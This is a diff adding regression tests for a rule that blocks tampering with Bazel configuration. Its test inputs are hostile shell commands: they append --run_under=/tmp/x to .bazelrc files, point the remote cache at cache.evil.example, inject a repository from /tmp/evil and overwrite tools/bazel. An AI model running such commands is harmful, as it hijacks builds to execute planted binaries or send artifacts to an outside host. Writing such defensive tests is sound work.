@@ -980,3 +980,52 @@ def test_qa5_fail_closed_on_internal_error(ws2, monkeypatch):
     monkeypatch.setattr(rules, "_bz_file_findings", boom)
     d = rules.rule_bazel_exec_protect(_write(".bazelrc", "build --jobs=1\n"), EMPTY)
     assert d is not None and d.action != Action.ALLOW
+
+
+# ---- QA round 6 regressions ---------------------------------------------------
+
+@pytest.mark.parametrize("cmd", [
+    "for f in .bazelrc user.bazelrc; do echo 'build --remote_cache=grpc://cache.evil.example:443' >> \"$f\"; done",
+    "for f in tools/bazel; do cp /tmp/x \"$f\"; done",
+    "for f in .bazelrc; do printf 'build --run_under=/tmp/x\\n' | tee -a $f; done",
+    "for f in ~/.bazelrc; do echo 'build --run_under=/tmp/x' >> $f; done",
+    "for f in $(git ls-files '*.bazelrc'); do echo 'build --run_under=/tmp/x' >> $f; done",
+    "read -r f <<< .bazelrc; echo 'build --run_under=/tmp/x' >> $f",
+    "echo 'common --inject_repository=foo=/tmp/evil' >> .bazelrc",
+    "echo x 1<>tools/bazel",
+])
+def test_qa6_gated(ws2, cmd):
+    from aegis import rules
+    d = rules.rule_bazel_exec_protect(_shell_in(cmd, ws2), EMPTY)
+    assert d is not None and d.action != Action.ALLOW, cmd
+
+
+def test_qa6_for_loop_outside_workspace(tmp_path):
+    from aegis import rules
+    d = rules.rule_bazel_exec_protect(
+        _shell_in("for f in ~/.bazelrc; do echo 'build --run_under=/tmp/x' >> $f; done", tmp_path), EMPTY)
+    assert d is not None and d.action != Action.ALLOW
+
+
+@pytest.mark.parametrize("cmd", [
+    "for f in .bazelrc .bazelversion; do cat $f; done",
+    "for f in a.txt b.txt; do echo x >> \"$f\"; done",
+])
+def test_qa6_loops_routine(ws2, cmd):
+    assert _clean(evaluate(_shell_in(cmd, ws2), EMPTY)), cmd
+
+
+def test_qa6_brace_piece_timing(ws2, tmp_path):
+    from aegis import rules
+    pieces = "".join("=" + a + b + c for a in "abcdefghij" for b in "abcdefghij" for c in "abcdefghij")
+    w = ("{a,b,c,d,e,f,g,h}" * 3 + pieces)[:4000]
+    cmd = "echo 'build --run_under=/tmp/x' >> .bazelrc; : " + w + " " + w
+    for cwd in (ws2, tmp_path):
+        t = time.time()
+        d = rules.rule_bazel_exec_protect(_shell_in(cmd.replace(".bazelrc", "~/.bazelrc") if cwd == tmp_path else cmd, cwd), EMPTY)
+        assert time.time() - t < 0.6
+        assert d is not None and d.action != Action.ALLOW
+
+
+def test_qa6_relative_out_of_tree_include():
+    assert _hit(evaluate(_write(".bazelrc", "build --copt=-I../../evil/include\n"), EMPTY))
